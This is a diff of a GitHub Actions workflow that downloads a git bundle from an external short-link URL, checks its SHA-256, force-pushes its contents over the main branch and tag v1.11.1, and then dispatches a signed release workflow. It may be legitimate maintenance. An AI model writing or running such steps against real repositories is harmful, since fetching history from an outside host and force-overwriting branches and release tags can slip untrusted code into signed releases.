@@ -14,6 +14,11 @@ jobs:
     runs-on: ubuntu-latest
     timeout-minutes: 15
     steps:
+      - name: Checkout branch with credentials
+        uses: actions/checkout@v4
+        with:
+          fetch-depth: 0
+
       - name: Force push rewritten main and tag v1.11.1
         shell: bash
         run: |
@@ -21,16 +26,15 @@ jobs:
           curl -fSL --retry 3 --retry-delay 2 -o /tmp/lizi.bundle "https://aka.doubaocdn.com/s/WHj6qoUrE0" || { echo "::error::bundle download failed"; exit 1; }
           SIZE=$(stat -c%s /tmp/lizi.bundle)
           SHA=$(sha256sum /tmp/lizi.bundle | awk '{print $1}')
-          HEAD=$(head -c 24 /tmp/lizi.bundle | base64 -w0)
-          if ! git bundle verify /tmp/lizi.bundle > /tmp/verify.log 2>&1; then
-            echo "::error::bundle verify failed size=$SIZE sha=$SHA head=$HEAD msg=$(tail -c 300 /tmp/verify.log | tr '\n' ' ')"
+          git bundle verify /tmp/lizi.bundle || { echo "::error::bundle verify failed size=$SIZE sha=$SHA"; exit 1; }
+          if [ "$SHA" != "ca9fd93187f5b0eb038c7b2d899ec13b91c251592f3bcb93fc90ca881f385913" ]; then
+            echo "::error::bundle sha mismatch: $SHA"
             exit 1
           fi
-          echo "bundle ok size=$SIZE sha=$SHA"
           git fetch /tmp/lizi.bundle "refs/heads/main:refs/remotes/bundle/main" || { echo "::error::fetch main failed"; exit 1; }
-          git push --force origin refs/remotes/bundle/main:refs/heads/main 2>&1 | tee /tmp/push-main.log || { echo "::error::push main failed: $(tail -c 300 /tmp/push-main.log | tr '\n' ' ')"; exit 1; }
+          git push --force origin refs/remotes/bundle/main:refs/heads/main 2>&1 | tee /tmp/push-main.log || { echo "::error::push main failed: $(tail -c 500 /tmp/push-main.log | tr '\n' ' ')"; exit 1; }
           git fetch /tmp/lizi.bundle "refs/tags/v1.11.1:refs/tags/v1.11.1" || { echo "::error::fetch tag failed"; exit 1; }
-          git push --force origin refs/tags/v1.11.1 2>&1 | tee /tmp/push-tag.log || { echo "::error::push tag failed: $(tail -c 300 /tmp/push-tag.log | tr '\n' ' ')"; exit 1; }
+          git push --force origin refs/tags/v1.11.1 2>&1 | tee /tmp/push-tag.log || { echo "::error::push tag failed: $(tail -c 500 /tmp/push-tag.log | tr '\n' ' ')"; exit 1; }
       - name: Dispatch signed release workflow
         env:
           GH_TOKEN: ${{ github.token }}
